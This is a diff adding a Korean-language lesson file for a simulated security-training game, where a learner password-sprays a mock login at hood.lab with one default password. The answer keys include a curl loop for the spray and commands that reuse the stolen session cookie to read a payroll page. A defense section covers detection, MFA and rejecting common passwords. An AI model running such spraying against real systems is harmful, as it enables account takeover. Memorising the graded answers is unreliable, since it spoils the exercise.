@@ -1,0 +1,109 @@
+title: 비밀번호 하나, 문은 여럿
+order: 2
+minutes: 9
+briefing: |
+  ~/welcome-mail.txt에 가입 때 주는 첫 비밀번호가 있다. ~/users.txt의 계정마다 딱 한 번씩 써 봐라.
+  통한 계정은 ~/victim.txt, 그 계정의 /me 응답은 ~/me.txt에 저장해라.
+  고친 창구 /v2/password에 그 비밀번호를 새로 정해 보고, 상태 코드를 ~/v2.txt에 적어라.
+user: rookie
+cwd: /home/rookie
+groups:
+  - { name: rookie, gid: 1000 }
+users:
+  - { name: rookie, uid: 1000, gid: 1000 }
+files:
+  - { path: /home/rookie, dir: true }
+  - path: /home/rookie/users.txt
+    content: |
+      hana
+      jiho
+      minji
+      sora
+      yuna
+  - path: /home/rookie/welcome-mail.txt
+    content: |
+      [신규 직원 안내] 첫 비밀번호는 Welcome2026 입니다.
+      첫 로그인 때 꼭 바꿔 주세요. (점검 범위: hood.lab 의 위 계정만, 한 번씩)
+http:
+  - on: POST hood.lab/login
+    form: ["id=sora", "pw=Welcome2026"]
+    status: 302
+    headers:
+      - "Location: /me"
+      - "Set-Cookie: session=p7rk2d"
+  - on: POST hood.lab/login
+    status: 401
+    body: |
+      아이디 또는 비밀번호가 맞지 않습니다.
+  - on: GET hood.lab/me
+    need: ["Cookie: session=p7rk2d"]
+    status: 200
+    body: |
+      sora 님 (회계팀)
+      이번 달 급여 명세 12건 보기 가능
+  - on: GET hood.lab/me
+    status: 401
+    body: |
+      로그인이 필요합니다.
+  - on: POST hood.lab/v2/password
+    form: ["pw=Welcome2026"]
+    status: 400
+    body: |
+      너무 흔하거나 이미 알려진 비밀번호입니다.
+  - on: POST hood.lab/v2/password
+    status: 200
+    body: |
+      바꿨습니다.
+goals:
+  - id: victim
+    text: "첫 비밀번호가 그대로인 계정 이름을 ~/victim.txt에 적기"
+    check: { type: file_text, path: /home/rookie/victim.txt, equals: "sora" }
+    hint:
+      direction: "비밀번호는 하나로 고정하고 아이디만 바꿔 돌려라. 한 계정당 한 번이다."
+      command: '`for u in $(cat users.txt); do … curl -s -d "id=$u&pw=…" …; done`'
+      answer:
+        - 'for u in $(cat users.txt); do echo "$u $(curl -s -i -d "id=$u&pw=Welcome2026" hood.lab/login | head -n 1)"; done'
+        - "echo sora > victim.txt"
+  - id: page
+    text: "그 계정으로 로그인해 /me 응답을 ~/me.txt에 저장하기"
+    check:
+      type: file_text
+      path: /home/rookie/me.txt
+      equals: |
+        sora 님 (회계팀)
+        이번 달 급여 명세 12건 보기 가능
+    hint:
+      direction: "로그인 응답의 `Set-Cookie:`를 저장해 두고 /me에 붙여 보내라."
+      command: "`curl -c 파일 -d '…' 주소`, `curl -b 파일 주소 > 파일`"
+      answer:
+        - "curl -c jar -d 'id=sora&pw=Welcome2026' hood.lab/login"
+        - "curl -b jar hood.lab/me > me.txt"
+  - id: block
+    text: "/v2/password에 그 비밀번호를 새로 정해 달라고 했을 때의 상태 코드를 ~/v2.txt에 적기"
+    check: { type: file_text, path: /home/rookie/v2.txt, equals: "400" }
+    hint:
+      direction: "`pw=` 칸에 흔한 비밀번호를 보내고 첫 줄을 읽어라."
+      command: "`curl -i -d 'pw=…' hood.lab/v2/password`"
+      answer:
+        - "curl -i -d 'pw=Welcome2026' hood.lab/v2/password"
+        - "echo 400 > v2.txt"
+nudge: "한 계정에 여러 번이 아니라, 여러 계정에 한 번이다. 반대로 생각해라."
+success:
+  line: "후훗… 문 다섯에 열쇠 하나. 한 놈이 게으르면 회사 전체가 열리지."
+  assisted: "한 계정에 여러 비밀번호가 아니라 **여러 계정에 흔한 비밀번호 하나**다. 잠금에 안 걸린다."
+  explain:
+    - "뿌리기(password spraying)는 계정마다 한두 번만 시도해서 계정 잠금을 피한다."
+    - "첫 비밀번호를 그대로 둔 계정 하나가 뚫렸다. 흔한 값은 사람이 생각보다 잘 안 바꾼다."
+    - "`/v2`는 흔한 비밀번호를 아예 받지 않는다. 여기에 MFA를 더하면 비밀번호 하나로는 못 들어온다."
+cards:
+  - id: auth-spray
+    title: "비밀번호 뿌리기"
+    command: "for u in $(cat users.txt); do curl …"
+    figure:
+      - { text: "users.txt", label: "알아낸 계정 목록" }
+      - { text: "Welcome2026", label: "흔한 비밀번호 하나", accent: true }
+      - { text: "curl -d", label: "계정마다 한 번" }
+    body: |
+      **원리** 계정은 바꾸고 비밀번호는 하나로 두면 잠금에 안 걸린다. **탐지** 한 출발지가 **여러 계정**에 실패한다.
+      **방어** 흔한·유출된 비밀번호 거절, MFA, 첫 비밀번호 강제 변경. 허락받은 계정만, 정한 횟수만 시도한다.
+    more: auth-spraying
